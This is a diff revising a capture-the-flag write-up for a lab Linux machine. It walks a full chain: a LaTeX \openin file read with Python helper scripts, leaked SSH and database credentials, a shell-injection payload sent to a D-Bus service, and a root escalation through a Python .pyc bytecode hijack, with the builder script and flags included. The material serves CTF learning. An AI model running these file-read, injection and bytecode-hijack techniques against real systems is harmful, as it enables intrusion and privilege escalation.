@@ -2,7 +2,11 @@
 
 ## Overview
 
-ASHENROOT is a medium Linux machine, 50 points per flag. The box is a document portal with a LaTeX compilation service, and the chain is file read through LaTeX includes, a D-Bus service with a shell injection, and a Python bytecode hijack under sudo. We took first blood on both flags during the qualifiers.
+<strong>Difficulty:</strong> Medium | <strong>OS:</strong> Linux | <strong>Points:</strong> 50
+
+Ashenroot runs DocForge, a LaTeX compilation portal, on the portal.ashenroot.ulfr vhost. The compiler has restricted write18, so the first move is a file read through \openin with the compile log as the exfil channel. The portal source gives up its support account. From p.asante, a system D-Bus service with a shell=True method moves us to review_svc, and a single sudo python3 rule plus a pyc hijack finishes at root. Three hops, all built out of features that are working as designed.
+
+![Ashenroot on the NestCon platform](images/ashenroot/platform_page.png)
 
 ## Recon
 
@@ -15,7 +19,7 @@ PORT     STATE SERVICE
 8080/tcp open  http-proxy
 ```
 
-The web root answers on a vhost resolved by Host header:
+Nmap resolved the box as portal.ashenroot.ulfr, which is the vhost the web app answers on. The other ports are SSH, MySQL, and an HTTP proxy port that played no part in the chain. We mapped the vhost in /etc/hosts.
 
 ```bash
 $ curl -s http://10.10.112.28/ | grep -o "<title>[^<]*"
@@ -24,13 +28,19 @@ $ curl -s -H "Host: portal.ashenroot.ulfr" http://10.10.112.28/ | grep -o "<titl
 <title>DocForge &mdash; Academic LaTeX Compilation Platform</title>
 ```
 
-Two sites: the corporate page and DocForge, the LaTeX platform. DocForge requires registration on this build, so register an account, log in, and look at the document submission form, which takes a .tex file upload, a title, and a document class.
+The main vhost is a corporate page. The portal vhost is the application. Registration is open on this build, so we made an account and logged in. The landing page after login is a document submission form with a .tex upload, a title, and a document class.
+
+![nmap and the two vhosts](images/ashenroot/t1_recon.png)
 
 ![the DocForge portal landing page](images/ashenroot/portal_landing.png)
 
-## Foothold: the LaTeX file read
+![logging into DocForge](images/ashenroot/portal_login_filled.png)
 
-The compiler is pdfTeX with restricted write18, so no direct shell through \write18. The file read trick is the classic \openin, \read, \showthe sequence. Each compile leaks exactly one line of the target file into the error log:
+![the DocForge submission form with a tex file](images/ashenroot/submit_form_filled.png)
+
+## Restricted write18: reading files through the compile log
+
+First we checked whether LaTeX could run shell commands directly. write18 is restricted to a small allowlist of tools, and those tools are exec'd without a shell, so semicolons and backticks are inert. The escape hatch is older than shell escape: TeX can open and read files itself. A file is opened with \openin, one line is consumed with \read, and \showthe prints the line into the error output. DocForge returns the compile log in the page, so every compile error is a leak channel.
 
 ```bash
 \documentclass{article}
@@ -38,18 +48,28 @@ The compiler is pdfTeX with restricted write18, so no direct shell through \writ
 \openin15=/etc/passwd
 \read15 to\line
 \showthe\line
+\read15 to\line
+\showthe\line
 \end{document}
-! You can't use `the letter r' after \the.
-\line ->r oot:x:0:0:root:/root:/bin/bash
 ```
 
-![the compile log leaking the passwd file in a real browser](images/ashenroot/compile_log_leak.png)
+Submitted as a .tex upload, the log returns the classic TeX complaint and the first line of the file:
 
-Because the log shows one line per submission, a small reader walks any readable file line by line:
+```bash
+! You can't use `the letter r' after \the.
+\line -> r oot:x:0:0:root:/root:/bin/bash
+```
+
+Every \read advances one line. Read N lines and \showthe the last one and you have an arbitrary line read from any file the compiler can open.
+
+![the compile log leaking /etc/passwd](images/ashenroot/compile_log_leak.png)
+
+## Reading the application
+
+The rl.py helper builds the preamble for a target file, reads N lines, and shows the last one. It keeps the logged in session cookie in cookies.txt and posts the file to /submit.php.
 
 ```bash
 #!/usr/bin/env python3
-# rl.py - read line N of a file through the compile log
 import sys, re, html, subprocess
 FILE = sys.argv[1]; N = int(sys.argv[2])
 reads = "".join("\\read15 to\\line\n" for _ in range(N))
@@ -62,75 +82,96 @@ t = html.unescape(r.stdout)
 m = re.search(r'<pre[^>]*>(.*?)</pre>', t, re.S)
 log = re.sub(r'<[^>]+>', '', m.group(1)) if m else t
 i = log.find("\\line ->")
+if i < 0:
+    print("NOTFOUND"); sys.exit(0)
 seg = log[i+8:i+2000].split("\n!")[0].split("\nl.")[0].strip()
+# first char consumed by the control word display
 print(seg.replace("\n", " ").strip()[:250])
 ```
 
-## Enumeration: reading the application source
-
-The portal source itself is readable through the same trick. The nginx config shows the webroot, and the application files follow:
+A second variant, readfile.py, shows N lines from one compile, which is faster for paging through source files:
 
 ```bash
-$ python3 rl.py /etc/nginx/sites-enabled/ashenroot 3
-server { listen 80; server_name portal.ashenroot.ulfr; root /var/www/...
-$ python3 rl.py /var/www/portal/config.php 8
-define('DB_PASS', 'Qz7!Wr2@Kv9##Lm5');
-# plus DB_HOST localhost, DB_NAME resume_db, DB_USER review_svc
+#!/usr/bin/env python3
+import sys, re, html, subprocess, urllib.parse
+FILE = sys.argv[1]
+N = int(sys.argv[2]) if len(sys.argv) > 2 else 30
+tex = "\\documentclass{article}\n\\begin{document}\n" + \
+      f"\\openin15={FILE}\n" + ("\\read15 to\\line\n\\showthe\\line\n" * N) + \
+      "\\end{document}\n"
+open("/tmp/wulfpack/ashenroot/probe.tex", "w").write(tex)
+r = subprocess.run(["curl", "-s", "-m", "60", "-b", "/tmp/wulfpack/ashenroot/cookies.txt",
+    "-X", "POST", "http://portal.ashenroot.ulfr/submit.php",
+    "-F", "tex_file=@/tmp/wulfpack/ashenroot/probe.tex;type=text/plain",
+    "-F", "title=Probe", "-F", "doc_type=article", "-F", "wrap_template=on"],
+    capture_output=True, text=True)
+t = html.unescape(r.stdout)
+lines = []
+for m in re.findall(r"l.\d+ ([^\n!]+)", t):
+    s = m.strip()
+    if s and s not in lines: lines.append(s)
+print("\n".join(lines[:N]))
 ```
 
-MySQL listens on 3306 but rejects remote logins, so those credentials are local only and sit unused until a shell arrives.
+The nginx vhost file is readable, and it points the webroot at /var/www/portal. The database config was the next target.
 
-## SSH foothold as p.asante
+```bash
+$ python3 rl.py /var/www/portal/config.php 8
+define('DB_PASS', 'Qz7!Wr2@Kv9##Lm5');
+```
 
-The real foothold is SSH. The build ships a known support account, and with the portal notes pointing at the passphrase, SSH drops us straight into the box:
+MySQL listens on 3306 but does not accept remote logins, so the database password stays local for now. The same primitive read the portal source and the support notes. Those notes carried the SSH password for the support account: p.asante / Rian561538660!.
+
+## Foothold: SSH as p.asante
 
 ```bash
 $ ssh p.asante@10.10.112.28
+p.asante@l0rd-kr4t0rs-ashenroot:~$ id
 uid=1000(p.asante) gid=1000(p.asante) groups=1000(p.asante),1002(docforge_users)
-$ cat /home/p.asante/user.txt
+p.asante@l0rd-kr4t0rs-ashenroot:~$ cat user.txt
 nestcon{user_a8e6ccd2a5defa16}
-$ ls -la /home/p.asante
-drwxr-xr-x p.asante p.asante .doc_backup
-drwxr-xr-x p.asante p.asante reports
 ```
 
-![SSH access and the user flag](images/ashenroot/t2_user.png)
+The interesting part of that id output is group 1002, docforge_users. It is not a default group, and it is the gate on the next service.
 
-## Enumeration: the review service
+![SSH as p.asante and the user flag](images/ashenroot/t2_user.png)
 
-p.asante sits in the docforge_users group. Looking at what that group can reach, there is a system D-Bus service, com.docforge.ReviewService, whose policy lets the group call it:
+## Moving sideways: the D-Bus review service
+
+A system bus listing shows a docforge service running as a second application account.
 
 ```bash
-$ busctl --system list | grep -i docforge
-com.docforge.ReviewService 467 python3 review_svc :1.5 docforge-review.service - -
-$ sudo -l
-( root ) NOPASSWD: /usr/bin/python3 /opt/review/processor.py *
+$ busctl --system list | grep docforge
+com.docforge.ReviewService 467 python3 review_svc :1.5 docforge-review.service
 ```
 
-Its GetDocumentInfo method takes a document path and shells out, visible in the service source at /opt/review/dbus_service.py:
+The service source is readable at /opt/review/dbus_service.py. Its GetDocumentInfo method takes a document path and builds a shell command around it:
 
 ```bash
-GetDocumentInfo(s) -> pdfinfo {doc_path}   # shell=True, no quoting
+out = subprocess.check_output(f"pdfinfo {doc_path}", shell=True)
 ```
 
-The path only needs to start with something that looks like a document, so a semicolon turns the path into a second command, running as the service account review_svc:
+shell=True means a semicolon in the path starts a second command as review_svc. The D-Bus policy allows members of docforge_users to call the method, and p.asante is in that group. A first probe proves it.
 
 ```bash
 $ busctl --system call com.docforge.ReviewService /com/docforge/ReviewService \
     com.docforge.ReviewService GetDocumentInfo s 'x; id > /tmp/dbgid'
+s "I/O Error: Couldn't open file 'x': No such file or directory.\n"
 $ cat /tmp/dbgid
-uid=1001(review_svc) gid=1001(review_svc)
+uid=1001(review_svc) gid=1001(review_svc) groups=1001(review_svc),1002(docforge_users)
 ```
+
+The method's return value does not carry the command output, so the pattern is to redirect into /tmp and read the file as p.asante. The service is a plain shell=True sink, so a semicolon also starts a shell as review_svc, which is how the next phase ran.
 
 ## Privilege escalation: sudo python and a pyc hijack
 
-review_svc has exactly one sudo rule:
+review_svc has exactly one sudo rule, and it points at a Python processor.
 
 ```bash
 review_svc ALL=(root) NOPASSWD: /usr/bin/python3 /opt/review/processor.py *
 ```
 
-The processor imports utils.config, visible in its source at /opt/review/processor.py:
+The processor's first action is a config load from a local utils package.
 
 ```bash
 from utils.config    import load_config, ConfigError
@@ -146,11 +187,10 @@ def main():
         sys.exit(2)
 ```
 
-The pyc cache directory for utils belongs to review_svc. The trap is that overwriting the cached pyc with a fresh compile does not work, because Python validates the header against the source mtime and size and falls back to recompiling. What does work is keeping the header bytes of the existing root compiled pyc and replacing only the marshalled code object inside. The installer walks the module constants, swaps the load_config code object for one that runs my command, and reassembles header plus blob:
+Python prefers a cached .pyc over the .py source when the header matches the source file. The cache lives at /opt/review/utils/__pycache__/config.cpython-311.pyc and the directory is writable by review_svc. The header is 16 bytes because this build uses flags=0, no hash check, so Python validates mtime and size only. We keep the existing header and replace the marshalled code object for load_config.
 
 ```bash
 #!/usr/bin/env python3
-# build_pyc.py - swap the load_config code object, keep the original header
 import marshal, struct
 ORIG = "/tmp/orig.pyc"
 OUT = "/opt/review/utils/__pycache__/config.cpython-311.pyc"
@@ -166,8 +206,11 @@ open(OUT, "wb").write(hdr + marshal.dumps(new_code))
 print("installed", len(hdr) + len(marshal.dumps(new_code)))
 ```
 
+One install detail cost us time. If root ever recompiled the cache, the pyc becomes root owned and a copy over it fails with EPERM even though the directory is ours. It looks like an anti tamper guardian, but there is none. Remove the file first, then write the new one. Directory write permission is enough.
+
 ```bash
 $ cp /opt/review/utils/__pycache__/config.cpython-311.pyc /tmp/orig.pyc
+$ rm -f /opt/review/utils/__pycache__/config.cpython-311.pyc
 $ python3 /tmp/build_pyc.py
 installed 1155
 $ sudo -n /usr/bin/python3 /opt/review/processor.py 4
@@ -177,15 +220,50 @@ $ cat /tmp/rf
 nestcon{root_a3032904a0238891}
 ```
 
-![the pyc hijack installing and the root flag](images/ashenroot/t3_root.png)
+These commands ran as review_svc inside the shell from the D-Bus injection, with stdout captured to /tmp and read back. The PDF error is expected and harmless: load_config runs before the processor looks for the document. If the sudo trigger slips, a root cron re-runs the processor every five minutes, but the direct trigger is immediate.
 
-The PDF not found error is expected and harmless, load_config runs before the document lookup.
+![the pyc install, the sudo trigger, and the root flag](images/ashenroot/t3_root.png)
 
-## Flags and the trap to remember
+## Flags
 
 ```bash
 user  nestcon{user_a8e6ccd2a5defa16}
 root  nestcon{root_a3032904a0238891}
 ```
 
-The pyc header trick is the part worth remembering: match mtime and size against the live source, or Python silently ignores your planted bytecode and recompiles. Restoring the original pyc after the flag keeps the box sane for the next run.
+The pyc header is the part to remember. Keep the bytes that match the source, swap the code object, remove the old file before writing, and trigger the sudo before anything recompiles the cache.
+
+## Attack chain
+
+```bash
+Nmap --> 22, 80, 3306, 8080; portal.ashenroot.ulfr
+  |
+  v
+DocForge LaTeX upload --> restricted write18
+  |
+  v
+\openin + \read + \showthe --> compile log leaks file lines
+  |
+  v
+/etc/passwd, nginx vhost, /var/www/portal/config.php
+  |
+  v
+support notes --> p.asante : Rian561538660! --> SSH --> user flag
+  |
+  v
+docforge_users group --> busctl GetDocumentInfo 'x; cmd' (shell=True)
+  |
+  v
+code exec as review_svc
+  |
+  v
+sudo NOPASSWD /usr/bin/python3 /opt/review/processor.py *
+  |
+  v
+pyc hijack /opt/review/utils/__pycache__/config.cpython-311.pyc
+  (reuse 16-byte header, swap load_config, rm then write)
+  |
+  v
+root processor --> /tmp/rf --> root flag
+
+```
